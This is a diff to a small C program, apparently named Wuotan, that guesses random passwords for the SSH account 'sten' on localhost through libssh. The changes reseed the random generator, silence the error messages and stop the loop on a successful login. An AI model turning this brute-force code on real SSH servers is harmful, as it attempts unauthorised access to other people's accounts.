@@ -7,9 +7,6 @@
 static const char simple_charset[] = {'a', 'b', 'c', 'd', 'e', 'f', 'g', 'h', 'i', 'j', 'k', 'l', 'm', 'n', 'o', 'p', 'q', 'r', 's', 't', 'u', 'v', 'w', 'x', 'y', 'z', '0', '1', '2', '3', '4', '5', '6', '7', '8', '9'};
 
 int generate_password(char **password, int *password_length) {
-
-    srand(time(NULL));
-
     int random_length = rand() % 16 + 4;
     //printf("Generated length: %d\n", random_length);
 
@@ -36,14 +33,14 @@ int try_password(char *username, char *password) {
  
     rc = ssh_connect(my_ssh_session);
     if (rc != SSH_OK) {
-        fprintf(stderr, "Error connecting to localhost: %s\n", ssh_get_error(my_ssh_session));
+        //fprintf(stderr, "Error connecting to localhost: %s\n", ssh_get_error(my_ssh_session));
         sleep(30);
         return 0;
     }
 
     rc = ssh_userauth_password(my_ssh_session, username, password);
     if (rc != SSH_AUTH_SUCCESS) {
-        fprintf(stderr, "Error authenticating with password: %s\n", ssh_get_error(my_ssh_session));
+        //fprintf(stderr, "Error authenticating with password: %s\n", ssh_get_error(my_ssh_session));
         ssh_disconnect(my_ssh_session);
         ssh_free(my_ssh_session);
         return 0;
@@ -60,12 +57,14 @@ int try_password(char *username, char *password) {
 
 int crack() {
     printf("Starting Wuotan...\n");
-
+    srand(time(NULL));
     for (int try = 0; try < 10; try++) {
         char *password;
         int password_length;
         generate_password(&password, &password_length);
-        try_password("sten", password);
+        if(try_password("sten", password)) {
+            break;
+        }
         free(password);
     }
     return 1;
